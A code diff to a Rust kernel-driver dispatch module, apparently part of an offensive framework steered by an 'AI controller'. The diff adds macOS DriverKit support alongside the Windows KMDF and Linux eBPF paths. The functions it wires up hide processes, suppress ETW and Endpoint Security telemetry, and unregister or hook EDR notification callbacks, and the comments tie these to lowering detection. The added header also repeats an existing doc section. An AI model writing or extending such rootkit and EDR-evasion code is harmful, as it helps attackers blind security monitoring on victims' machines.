@@ -1,4 +1,4 @@
-//! Kernel Driver Module — unified API for Windows KMDF and Linux eBPF
+//! Kernel Driver Module — unified API for Windows KMDF, Linux eBPF, and macOS IOKit/DriverKit
 //!
 //! This is the single entry point the AI controller and ZTL-Max use to interact
 //! with the kernel driver regardless of platform.
@@ -9,9 +9,22 @@
 //!      ↓ KernelDriver::send() / hide_process()
 //! driver/mod.rs  ← this file — platform dispatch
 //!      ↓
-//! Windows: kmdf_stub → DeviceIoControl → \\.\ZtlDriver (KMDF)
-//! Linux:   ebpf_stub → BPF map IPC → eBPF program (kprobes)
+//! Windows: kmdf_stub  → DeviceIoControl    → \\.\ZtlDriver (KMDF)
+//! Linux:   ebpf_stub  → BPF map IPC        → eBPF program (kprobes)
+//! macOS:   macos_stub → IOConnectCallMethod → ZtlDriver.dext (DriverKit)
 //! ```
+//!
+//! ## ARM64 Note
+//! All three platform stubs work natively on aarch64:
+//! - Windows ARM: WOW64 + KMDF IOCTL path is unchanged
+//! - Linux ARM:   eBPF BPF syscalls work on aarch64 kernels (>= 4.4)
+//! - macOS ARM:   Mach/IOKit traps are identical on Apple Silicon
+//! Architecture-specific code lives in `stealth/indirect_syscall.rs`.
+//!
+//! ## Capability-Based Decisions
+//! The AI controller calls `query_capabilities()` at startup. If the driver
+//! reports `dkom_available`, evasion modules that benefit from process hiding
+//! get a permanent score boost (lower detection probability).
 //!
 //! ## Capability-Based Decisions
 //! The AI controller calls `query_capabilities()` at startup. If the driver
@@ -25,6 +38,9 @@ pub mod kmdf_stub;
 
 #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
 pub mod ebpf_stub;
+
+#[cfg(all(target_os = "macos", feature = "kernel-driver"))]
+pub mod macos_stub;
 
 use ipc::{KernelMsg, caps};
 
@@ -99,25 +115,33 @@ impl KernelDriver {
         { return kmdf_stub::hide_process(pid); }
         #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
         { return ebpf_stub::hide_process(pid); }
+        #[cfg(all(target_os = "macos", feature = "kernel-driver"))]
+        { return macos_stub::hide_process(pid); }
         #[allow(unreachable_code)]
         false
     }
 
-    /// Disable EDR ETW providers (suppress kernel telemetry to userland AV).
+    /// Disable EDR ETW providers / ESF subscriptions (suppress kernel telemetry).
+    /// On macOS: patches Endpoint Security Framework audit events for this process.
     pub fn patch_etw(&self, edr_vendor: u8) -> bool {
         if !self.caps.etw_patch_available { return false; }
         #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
         { return kmdf_stub::patch_etw(edr_vendor); }
+        #[cfg(all(target_os = "macos", feature = "kernel-driver"))]
+        { return macos_stub::patch_etw(edr_vendor); }
         #[allow(unreachable_code)]
         false
     }
 
     /// Register intercept on EDR process/thread notify callbacks.
-    /// Prevents the EDR from being notified of process creation/injection.
+    /// On Windows: hooks PsSetCreateProcessNotifyRoutine.
+    /// On macOS: unregisters competing EDR ESF client subscriptions.
     pub fn intercept_edr(&self, edr_vendor: u8) -> bool {
         if !self.caps.edr_intercept { return false; }
         #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
         { return kmdf_stub::intercept_edr_callback(edr_vendor); }
+        #[cfg(all(target_os = "macos", feature = "kernel-driver"))]
+        { return macos_stub::intercept_edr_callback(edr_vendor); }
         #[allow(unreachable_code)]
         false
     }
@@ -141,6 +165,8 @@ pub fn query_capabilities() -> DriverCapabilities {
     { return kmdf_stub::query(); }
     #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
     { return ebpf_stub::query(); }
+    #[cfg(all(target_os = "macos", feature = "kernel-driver"))]
+    { return macos_stub::query(); }
     #[allow(unreachable_code)]
     DriverCapabilities::default()
 }
